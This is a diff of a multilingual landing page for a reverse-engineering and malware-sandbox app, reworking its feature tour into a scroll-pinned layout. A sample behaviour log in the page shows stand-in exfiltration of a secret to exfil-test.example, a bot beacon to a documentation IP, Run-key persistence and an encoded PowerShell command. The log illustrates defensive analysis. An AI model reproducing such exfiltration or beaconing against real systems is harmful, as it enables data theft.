@@ -14,7 +14,9 @@
 :root { --paper: #f2f0ea; --plate: #faf9f5; --ink: #121110; --muted: #5b564d; --red: #d8161d; color-scheme: light; }
 * { box-sizing: border-box; margin: 0; padding: 0; }
 html { scroll-behavior: smooth; }
-body { background: var(--paper); color: var(--ink); font: 16px/1.6 "Segoe UI", system-ui, sans-serif; overflow-x: hidden; }
+html.stepped { scroll-behavior: auto; scrollbar-width: none; }
+html.stepped::-webkit-scrollbar { display: none; }
+body { background: var(--paper); color: var(--ink); font: 16px/1.6 "Segoe UI", system-ui, sans-serif; overflow-x: clip; }
 ::selection { background: #f6bcc2; color: #23060a; }
 .splash { position: fixed; inset: 0; z-index: 100; width: 100vw; height: 100vh; }
 #veil { display: none; }
@@ -23,7 +25,7 @@ body { background: var(--paper); color: var(--ink); font: 16px/1.6 "Segoe UI", s
 a { color: inherit; }
 :focus-visible { outline: 3px solid var(--red); outline-offset: 3px; }
 h1, h2, h3, .brand { font-family: Bahnschrift, "Segoe UI", system-ui, sans-serif; }
-h1 { font-size: clamp(42px, 6vw, 74px); line-height: 1.02; font-weight: 700; max-width: 13ch; }
+h1 { font-size: clamp(31px, 5vw, 60px); line-height: 1.08; font-weight: 700; white-space: pre-line; }
 h2 { font-size: clamp(28px, 3.4vw, 40px); line-height: 1.15; margin-bottom: 12px; }
 p { max-width: 62ch; }
 .muted { color: var(--muted); }
@@ -55,7 +57,7 @@ nav a:hover::after { right: 0; }
 .hero { padding: 54px 0 70px; display: grid; gap: 46px; }
 .lead { display: grid; grid-template-columns: minmax(0, 6fr) minmax(0, 5fr); gap: 36px; align-items: center; }
 .words { display: grid; gap: 22px; }
-#art { display: block; width: 100%; aspect-ratio: 840 / 540; }
+#art { display: block; width: 100%; aspect-ratio: 840 / 560; }
 .actions { display: flex; flex-wrap: wrap; gap: 14px; align-items: center; margin-top: 4px; }
 .button { display: inline-block; border: 2px solid var(--ink); border-radius: 3px; padding: 11px 22px; text-decoration: none; font-weight: 700; transition: box-shadow 0.15s, translate 0.15s; }
 .button:hover { box-shadow: 5px 5px 0 var(--ink); translate: -3px -3px; }
@@ -66,7 +68,51 @@ nav a:hover::after { right: 0; }
 .hero > .shot { box-shadow: 12px 12px 0 var(--red); }
 .hero > .shot:hover { box-shadow: 16px 16px 0 var(--red); }
 section { padding: 0 0 84px; }
-section > .rule { margin-bottom: 66px; }
+.tour { padding: 0; margin-inline: calc(50% - 50vw); }
+.chapters { display: none; }
+.steps { width: min(1140px, 100% - 40px); margin-inline: auto; display: grid; gap: 70px; padding-bottom: 84px; }
+.step { display: grid; grid-template-columns: minmax(0, 1fr); gap: 22px; }
+.plate { min-width: 0; }
+.say { display: grid; gap: 10px; }
+.plate img { cursor: zoom-in; }
+.pinned .stage { position: sticky; top: 0; height: 100vh; width: min(1500px, 100% - 110px); margin-inline: auto; display: grid; grid-template-rows: auto minmax(0, 1fr); gap: 18px; padding: 26px 0 34px; }
+.pinned .chapters { display: flex; flex-wrap: wrap; justify-content: center; gap: 6px; }
+.chapters button { font: 700 15px/1 "Segoe UI", system-ui, sans-serif; color: var(--ink); background: none; border: 2px solid transparent; border-radius: 3px; padding: 9px 14px; cursor: pointer; transition: border-color 0.15s, background 0.15s, color 0.15s; }
+.chapters button:hover { border-color: var(--ink); }
+.chapters button[aria-current="true"] { background: var(--ink); color: var(--paper); }
+.pinned .steps { width: auto; margin: 0; padding: 0; position: relative; display: block; }
+.pinned .step { position: absolute; inset: 0; grid-template-columns: minmax(250px, 3fr) minmax(0, 8fr); gap: 46px; align-items: center; pointer-events: none; }
+.pinned .say { opacity: 0; translate: 0 26px; transition: opacity 0.3s, translate 0.4s ease-out; }
+.pinned .step.on .say { opacity: 1; translate: 0 0; pointer-events: auto; transition-delay: 0.12s; }
+.pinned .plate { height: 100%; display: flex; align-items: center; justify-content: center; min-height: 0; opacity: 0; translate: 0 70vh; rotate: 5deg; transition: translate 0.6s cubic-bezier(0.2, 0.8, 0.2, 1), rotate 0.6s cubic-bezier(0.2, 0.8, 0.2, 1), scale 0.5s, opacity 0.25s; }
+.pinned .plate > * { max-width: 100%; max-height: 100%; }
+.pinned .plate img { width: auto; height: auto; max-height: min(100%, calc(100vh - 150px)); }
+.pinned .step.on .plate { opacity: 1; translate: 0 0; rotate: 0deg; pointer-events: auto; }
+.pinned .step.past .plate { opacity: 1; translate: -14px -14px; rotate: -2.2deg; scale: 0.96; }
+.pinned .step.past:nth-child(even) .plate { translate: 16px -18px; rotate: 2deg; }
+.pinned .step.deep .plate { opacity: 0; }
+.pinned .log { font-size: clamp(13px, 1.25vw, 18px); width: 100%; }
+.motion .pinned .log span { opacity: 0; transition: opacity 0.05s; }
+.motion .pinned .step.on .log span, .motion .pinned .step.past .log span { opacity: 1; }
+#dots { display: none; }
+.stepped #dots { position: fixed; right: 14px; top: 50%; translate: 0 -50%; z-index: 30; display: flex; flex-direction: column; align-items: center; gap: 2px; }
+#dots button { width: 18px; height: 18px; display: grid; place-items: center; background: none; border: 0; cursor: pointer; }
+#dots button::before { content: ""; width: 7px; height: 7px; border-radius: 50%; border: 1.5px solid var(--ink); background: var(--paper); transition: height 0.25s, background 0.25s, border-color 0.25s, border-radius 0.25s; }
+#dots button:hover::before { background: var(--ink); }
+#dots button[aria-current="true"] { height: 34px; }
+#dots button[aria-current="true"]::before { height: 24px; border-radius: 4px; background: var(--red); border-color: var(--red); }
+@media (max-width: 1000px) {
+  .pinned .stage { width: min(100% - 64px, 760px); gap: 12px; padding: 16px 0 22px; }
+  .pinned .step { grid-template-columns: minmax(0, 1fr); grid-template-rows: auto minmax(0, 1fr); gap: 16px; align-items: stretch; }
+  .pinned .say { text-align: center; justify-items: center; }
+  .pinned .plate img { max-height: min(100%, calc(100vh - 290px)); }
+  .pinned .log { font-size: 13px; }
+  .chapters button { padding: 7px 9px; font-size: 13px; }
+}
+#zoom { margin: auto; padding: 0; border: 0; background: none; max-width: 96vw; max-height: 94vh; cursor: zoom-out; }
+#zoom img { display: block; max-width: 96vw; max-height: 94vh; border: 3px solid var(--ink); background: var(--plate); }
+#zoom::backdrop { background: rgb(242 240 234 / 0.94); }
+@media (max-width: 1000px) { section > .rule { margin-bottom: 66px; }
 .two { display: grid; grid-template-columns: minmax(0, 4fr) minmax(0, 7fr); gap: 48px; align-items: center; }
 .two + .two, .two + .gallery { margin-top: 64px; }
 .gallery { display: grid; grid-template-columns: repeat(2, minmax(0, 1fr)); gap: 40px; margin-top: 36px; }
@@ -89,8 +135,6 @@ html body #star .head path { fill: var(--red); stroke: var(--paper); stroke-widt
 html body #star .head path + path { display: none; }
 .motion .reveal { opacity: 0; translate: 0 22px; transition: opacity 0.5s, translate 0.5s ease-out; }
 .motion .reveal.in { opacity: 1; translate: 0 0; }
-.motion .log span { opacity: 0; transition: opacity 0.05s; }
-.motion .log.in span { opacity: 1; }
 .motion .hero > *, .motion .words > * { animation: arrive 0.5s ease-out both; animation-delay: 2.2s; }
 .motion .lead { animation: none; }
 @keyframes arrive { from { opacity: 0; translate: 0 16px; } }
@@ -99,6 +143,8 @@ html body #star .head path + path { display: none; }
 </head>
 <body>
 <div id="veil"></div>
+<div id="dots"></div>
+<dialog id="zoom"><img alt=""></dialog>
 <div class="wrap">
   <header>
     <a class="brand" href="./"><img src="img/logo.png" alt="">alsoRE</a>
@@ -129,7 +175,7 @@ html body #star .head path + path { display: none; }
     <div class="hero">
       <div class="lead">
       <div class="words">
-      <h1 data-en="Reverse engineering without the chores." data-de="Reverse Engineering ohne Kleinkram." data-ru="Реверс-инжиниринг без рутины.">Reverse engineering, angarya olmadan.</h1>
+      <h1 data-en="Reverse engineering,&#10;all on one bench." data-de="Reverse Engineering&#10;an einer Werkbank." data-ru="Реверс-инжиниринг&#10;на одном столе.">Reverse engineering,&#10;tek masada.</h1>
       <p class="muted" data-en="alsoRE puts the whole bench in one app: install your tools and their plugins, look into a file, run it in a sandbox when you need to, and wire your coding agents and local models to the same setup." data-de="alsoRE bringt die ganze Werkbank in eine App: Werkzeuge und Plugins installieren, in eine Datei hineinsehen, sie bei Bedarf in der Sandbox ausführen und Coding-Agenten und lokale Modelle an dieselbe Umgebung anschließen." data-ru="alsoRE собирает всё рабочее место в одном приложении: установите инструменты и плагины, загляните внутрь файла, при необходимости запустите его в песочнице и подключите агентов и локальные модели к той же среде.">alsoRE bütün masayı tek uygulamada toplar: araçlarını ve eklentilerini kur, dosyanın içine bak, gerekirse Sandbox'ta çalıştır, kod agentlarını ve yerel modellerini aynı düzene bağla.</p>
       <div class="actions">
         <a class="button primary" href="https://github.com/papiniz/alsoRE/releases/latest/download/alsoRE-Setup.exe" data-en="Download for Windows" data-de="Für Windows herunterladen" data-ru="Скачать для Windows">Windows için indir</a>
@@ -156,49 +202,68 @@ html body #star .head path + path { display: none; }
       </div>
     </section>
 
-    <section id="analiz">
-      <svg class="rule" aria-hidden="true"><path/></svg>
-      <div class="two reveal">
-        <div>
-          <h2 data-en="Read the file first" data-de="Erst die Datei lesen" data-ru="Сначала прочитайте файл">Önce dosyayı oku</h2>
-          <p class="muted" data-en="Hashes, sections, entropy, imports, strings, packer hints and an optional VirusTotal lookup. One click opens it in IDA, Ghidra or x64dbg." data-de="Hashes, Sektionen, Entropie, Importe, Zeichenketten, Packer-Hinweise und auf Wunsch eine VirusTotal-Abfrage. Ein Klick öffnet die Datei in IDA, Ghidra oder x64dbg." data-ru="Хеши, секции, энтропия, импорты, строки, признаки упаковщика и по желанию запрос в VirusTotal. Один клик открывает файл в IDA, Ghidra или x64dbg.">Özetler, bölümler, entropi, import'lar, dizgeler, packer ipuçları ve isteğe bağlı VirusTotal sorgusu. Tek tıkla IDA, Ghidra ya da x64dbg'de açılır.</p>
+    <section id="analiz" class="tour">
+      <div class="stage">
+        <div class="chapters">
+          <button type="button" data-step="0" data-en="File" data-de="Datei" data-ru="Файл">Dosya</button>
+          <button type="button" data-step="1" data-en="Watch" data-de="Beobachten" data-ru="Наблюдение">İzleme</button>
+          <button type="button" data-step="2" data-en="Findings" data-de="Befunde" data-ru="Находки">Bulgular</button>
+          <button type="button" data-step="3" data-en="Network" data-de="Netzwerk" data-ru="Сеть">Ağ</button>
+          <button type="button" data-step="4" data-en="Processes" data-de="Prozesse" data-ru="Процессы">Süreçler</button>
+          <button type="button" data-step="5" data-en="Agents" data-de="Agenten" data-ru="Агенты">Agentlar</button>
+          <button type="button" data-step="6" data-en="Models" data-de="Modelle" data-ru="Модели">Modeller</button>
         </div>
-        <img class="shot" src="img/triage.png" width="1600" height="1040" alt="Statik dosya incelemesi" loading="lazy">
-      </div>
-      <div class="two reveal">
-        <div>
-          <h2 data-en="Then watch it run" data-de="Dann beim Laufen zusehen" data-ru="Затем посмотрите, как он работает">Sonra çalışırken izle</h2>
-          <p class="muted" data-en="In Windows Sandbox, with no network card by default: a fake internet answers, so you read what the program sends without letting it reach anyone." data-de="In der Windows-Sandbox, standardmäßig ohne Netzwerkkarte: Ein simuliertes Internet antwortet, und du liest, was das Programm sendet, ohne dass es jemanden erreicht." data-ru="В песочнице Windows, по умолчанию без сетевой карты: отвечает поддельный интернет, и вы читаете, что отправляет программа, не давая этому никуда уйти.">Windows Sandbox içinde, varsayılan olarak ağ kartı olmadan: sahte internet yanıt verir, programın ne gönderdiğini kimseye ulaşmadan okursun.</p>
+        <div class="steps">
+          <article class="step">
+            <div class="say">
+              <h2 data-en="Read the file first" data-de="Erst die Datei lesen" data-ru="Сначала прочитайте файл">Önce dosyayı oku</h2>
+              <p class="muted" data-en="Hashes, sections, entropy, imports, strings, packer hints and an optional VirusTotal lookup. One click opens it in IDA, Ghidra or x64dbg." data-de="Hashes, Sektionen, Entropie, Importe, Zeichenketten, Packer-Hinweise und auf Wunsch eine VirusTotal-Abfrage. Ein Klick öffnet die Datei in IDA, Ghidra oder x64dbg." data-ru="Хеши, секции, энтропия, импорты, строки, признаки упаковщика и по желанию запрос в VirusTotal. Один клик открывает файл в IDA, Ghidra или x64dbg.">Özetler, bölümler, entropi, import'lar, dizgeler, packer ipuçları ve isteğe bağlı VirusTotal sorgusu. Tek tıkla IDA, Ghidra ya da x64dbg'de açılır.</p>
+            </div>
+            <figure class="plate"><img class="shot" src="img/triage.png" width="1600" height="1040" alt="Statik dosya incelemesi" loading="lazy"></figure>
+          </article>
+          <article class="step">
+            <div class="say">
+              <h2 data-en="Then watch it run" data-de="Dann beim Laufen zusehen" data-ru="Затем посмотрите, как он работает">Sonra çalışırken izle</h2>
+              <p class="muted" data-en="In Windows Sandbox, with no network card by default: a fake internet answers, so you read what the program sends without letting it reach anyone." data-de="In der Windows-Sandbox, standardmäßig ohne Netzwerkkarte: Ein simuliertes Internet antwortet, und du liest, was das Programm sendet, ohne dass es jemanden erreicht." data-ru="В песочнице Windows, по умолчанию без сетевой карты: отвечает поддельный интернет, и вы читаете, что отправляет программа, не давая этому никуда уйти.">Windows Sandbox içinde, varsayılan olarak ağ kartı olmadan: sahte internet yanıt verir, programın ne gönderdiğini kimseye ulaşmadan okursun.</p>
+            </div>
+            <figure class="plate"><pre class="log" aria-label="Rapordan örnek"><span><i data-en="From a run of our own harmless test script" data-de="Aus einem Lauf unseres eigenen harmlosen Testskripts" data-ru="Из запуска нашего безвредного тестового скрипта">Kendi zararsız deneme betiğimizin raporundan</i></span><span><b>POST</b> https://exfil-test.example/upload</span><span>     secret=hunter2&amp;from=WDAGUtilityAccount</span><span><b>TCP </b> 198.51.100.9:8081</span><span>     BOT|HELLO|DESKTOP-7QK2M4P</span><span><b>REG </b> HKCU\...\CurrentVersion\Run</span><span>     Updater = ...\AppData\Roaming\updater.exe</span><span><b>CMD </b> powershell -EncodedCommand VwByAGkAdABl...</span><span>     Write-Output 'decoded stage'</span></pre></figure>
+          </article>
+          <article class="step">
+            <div class="say">
+              <h2 data-en="The findings that matter" data-de="Die wichtigen Befunde" data-ru="Самые важные находки">Önemli bulgular</h2>
+              <p class="muted" data-en="Persistence, data sent, hidden commands and dropped programs, with MITRE ATT&amp;CK codes." data-de="Persistenz, gesendete Daten, versteckte Befehle und abgelegte Programme, mit MITRE-ATT&amp;CK-Codes." data-ru="Закрепление, отправленные данные, скрытые команды и оставленные программы, с кодами MITRE ATT&amp;CK.">Kalıcılık, gönderilen veri, gizlenmiş komutlar ve bırakılan programlar, MITRE ATT&amp;CK kodlarıyla.</p>
+            </div>
+            <figure class="plate"><img class="shot" src="img/report.png" width="1600" height="1040" alt="Davranış raporunda önemli bulgular" loading="lazy"></figure>
+          </article>
+          <article class="step">
+            <div class="say">
+              <h2 data-en="What was sent" data-de="Was gesendet wurde" data-ru="Что было отправлено">Ne gönderildi</h2>
+              <p class="muted" data-en="Requests with headers and bodies, HTTPS included, and the process behind each one." data-de="Anfragen mit Kopfzeilen und Inhalt, auch über HTTPS, und der Prozess hinter jeder einzelnen." data-ru="Запросы с заголовками и телом, включая HTTPS, и процесс, стоящий за каждым.">Başlıkları ve gövdeleriyle istekler (HTTPS dahil) ve her birinin arkasındaki süreç.</p>
+            </div>
+            <figure class="plate"><img class="shot" src="img/network.png" width="1600" height="1040" alt="Gönderilen istekler, başlıklar ve gövdeler" loading="lazy"></figure>
+          </article>
+          <article class="step">
+            <div class="say">
+              <h2 data-en="Processes and commands" data-de="Prozesse und Befehle" data-ru="Процессы и команды">Süreçler ve komutlar</h2>
+              <p class="muted" data-en="The process tree, command lines and decoded PowerShell scripts." data-de="Prozessbaum, Befehlszeilen und entschlüsselte PowerShell-Skripte." data-ru="Дерево процессов, командные строки и расшифрованные сценарии PowerShell.">Süreç ağacı, komut satırları ve çözülmüş PowerShell betikleri.</p>
+            </div>
+            <figure class="plate"><img class="shot" src="img/processes.png" width="1600" height="1040" alt="Süreç ağacı ve komut satırları" loading="lazy"></figure>
+          </article>
+          <article class="step">
+            <div class="say">
+              <h2 data-en="Agents and models" data-de="Agenten und Modelle" data-ru="Агенты и модели">Agentlar ve modeller</h2>
+              <p class="muted" data-en="MCP servers, skills and slash commands for Claude Code, Codex, OpenCode and Antigravity, one place for their memory and quota, and local GGUF models from Hugging Face." data-de="MCP-Server, Skills und Slash-Befehle für Claude Code, Codex, OpenCode und Antigravity, Speicher und Kontingent an einem Ort und lokale GGUF-Modelle von Hugging Face." data-ru="MCP-серверы, скиллы и слэш-команды для Claude Code, Codex, OpenCode и Antigravity, их память и квоты в одном месте и локальные GGUF-модели с Hugging Face.">Claude Code, Codex, OpenCode ve Antigravity için MCP sunucuları, skiller ve slash komutları; hafıza ve kotaları tek yerde; Hugging Face'ten yerel GGUF modelleri.</p>
+            </div>
+            <figure class="plate"><img class="shot" src="img/pool.png" width="1600" height="1040" alt="MCP ve skill havuzu" loading="lazy"></figure>
+          </article>
+          <article class="step">
+            <div class="say">
+              <h2 data-en="Local models" data-de="Lokale Modelle" data-ru="Локальные модели">Yerel modeller</h2>
+              <p class="muted" data-en="Sorted by likes, with a chat for the ones you download." data-de="Nach Likes sortiert, mit Chat für die heruntergeladenen." data-ru="Отсортированы по лайкам, со скачанными можно общаться в чате.">Beğeniye göre sıralı; indirdiklerinle sohbet edebilirsin.</p>
+            </div>
+            <figure class="plate"><img class="shot" src="img/models.png" width="1600" height="1040" alt="Model listesi" loading="lazy"></figure>
+          </article>
         </div>
-        <pre class="log" aria-label="Rapordan örnek"><span><i data-en="From a run of our own harmless test script" data-de="Aus einem Lauf unseres eigenen harmlosen Testskripts" data-ru="Из запуска нашего безвредного тестового скрипта">Kendi zararsız deneme betiğimizin raporundan</i></span><span><b>POST</b> https://exfil-test.example/upload</span><span>     secret=hunter2&amp;from=WDAGUtilityAccount</span><span><b>TCP </b> 198.51.100.9:8081</span><span>     BOT|HELLO|DESKTOP-7QK2M4P</span><span><b>REG </b> HKCU\...\CurrentVersion\Run</span><span>     Updater = ...\AppData\Roaming\updater.exe</span><span><b>CMD </b> powershell -EncodedCommand VwByAGkAdABl...</span><span>     Write-Output 'decoded stage'</span></pre>
-      </div>
-      <div class="gallery">
-        <figure class="reveal">
-          <img class="shot" src="img/report.png" width="1600" height="1040" alt="Davranış raporunda önemli bulgular" loading="lazy">
-          <figcaption><strong data-en="The findings that matter" data-de="Die wichtigen Befunde" data-ru="Самые важные находки">Önemli bulgular</strong><span data-en="Persistence, data sent, hidden commands and dropped programs, with MITRE ATT&amp;CK codes." data-de="Persistenz, gesendete Daten, versteckte Befehle und abgelegte Programme, mit MITRE-ATT&amp;CK-Codes." data-ru="Закрепление, отправленные данные, скрытые команды и оставленные программы, с кодами MITRE ATT&amp;CK.">Kalıcılık, gönderilen veri, gizlenmiş komutlar ve bırakılan programlar, MITRE ATT&amp;CK kodlarıyla.</span></figcaption>
-        </figure>
-        <figure class="reveal">
-          <img class="shot" src="img/network.png" width="1600" height="1040" alt="Gönderilen istekler, başlıklar ve gövdeler" loading="lazy">
-          <figcaption><strong data-en="What was sent" data-de="Was gesendet wurde" data-ru="Что было отправлено">Ne gönderildi</strong><span data-en="Requests with headers and bodies, HTTPS included, and the process behind each one." data-de="Anfragen mit Kopfzeilen und Inhalt, auch über HTTPS, und der Prozess hinter jeder einzelnen." data-ru="Запросы с заголовками и телом, включая HTTPS, и процесс, стоящий за каждым.">Başlıkları ve gövdeleriyle istekler (HTTPS dahil) ve her birinin arkasındaki süreç.</span></figcaption>
-        </figure>
-      </div>
-    </section>
-
-    <section id="agentlar">
-      <svg class="rule" aria-hidden="true"><path/></svg>
-      <div class="reveal">
-        <h2 data-en="Agents and models" data-de="Agenten und Modelle" data-ru="Агенты и модели">Agentlar ve modeller</h2>
-        <p class="muted" data-en="MCP servers, skills and slash commands for Claude Code, Codex, OpenCode and Antigravity, one place for their memory and quota, and local GGUF models from Hugging Face." data-de="MCP-Server, Skills und Slash-Befehle für Claude Code, Codex, OpenCode und Antigravity, Speicher und Kontingent an einem Ort und lokale GGUF-Modelle von Hugging Face." data-ru="MCP-серверы, скиллы и слэш-команды для Claude Code, Codex, OpenCode и Antigravity, их память и квоты в одном месте и локальные GGUF-модели с Hugging Face.">Claude Code, Codex, OpenCode ve Antigravity için MCP sunucuları, skiller ve slash komutları; hafıza ve kotaları tek yerde; Hugging Face'ten yerel GGUF modelleri.</p>
-      </div>
-      <div class="gallery">
-        <figure class="reveal">
-          <img class="shot" src="img/pool.png" width="1600" height="1040" alt="MCP ve skill havuzu" loading="lazy">
-          <figcaption><strong data-en="MCP and skill pool" data-de="MCP- und Skill-Pool" data-ru="Каталог MCP и скиллов">MCP ve skill havuzu</strong><span data-en="Add to the agents you pick, through a gateway that saves tokens." data-de="Füge sie den gewählten Agenten hinzu, über ein Gateway, das Tokens spart." data-ru="Добавляйте выбранным агентам через шлюз, который экономит токены.">Seçtiğin agentlara, token tasarrufu sağlayan geçit üzerinden ekle.</span></figcaption>
-        </figure>
-        <figure class="reveal">
-          <img class="shot" src="img/models.png" width="1600" height="1040" alt="Model listesi" loading="lazy">
-          <figcaption><strong data-en="Local models" data-de="Lokale Modelle" data-ru="Локальные модели">Yerel modeller</strong><span data-en="Sorted by likes, with a chat for the ones you download." data-de="Nach Likes sortiert, mit Chat für die heruntergeladenen." data-ru="Отсортированы по лайкам, со скачанными можно общаться в чате.">Beğeniye göre sıralı; indirdiklerinle sohbet edebilirsin.</span></figcaption>
-        </figure>
       </div>
     </section>
 
@@ -227,6 +292,7 @@ html body #star .head path + path { display: none; }
   </footer>
 </div>
 <script src="lang.js"></script>
+<script src="scroll.js"></script>
 <script>
   const rules = [...document.querySelectorAll(".rule")];
   const draw = () => {
@@ -268,8 +334,6 @@ html body #star .head path + path { display: none; }
         seen.unobserve(entry.target);
         entry.target.classList.add("in");
         entry.target.querySelectorAll("[data-count]").forEach(count);
-        entry.target.querySelectorAll(".log span").forEach((line, i) => (line.style.transitionDelay = `${250 + i * 130}ms`));
-        entry.target.querySelector(".log")?.classList.add("in");
       }
     }, { threshold: 0.2 });
     document.querySelectorAll(".reveal").forEach((n) => seen.observe(n));
@@ -305,7 +369,7 @@ html body #star .head path + path { display: none; }
       drawn = key;
       const scale = width / 840;
       art.width = width;
-      art.height = Math.round(540 * scale);
+      art.height = Math.round(560 * scale);
       pencil.setTransform(scale, 0, 0, scale, -420 * scale, -195 * scale);
       scene(pencil, t, true);
     }
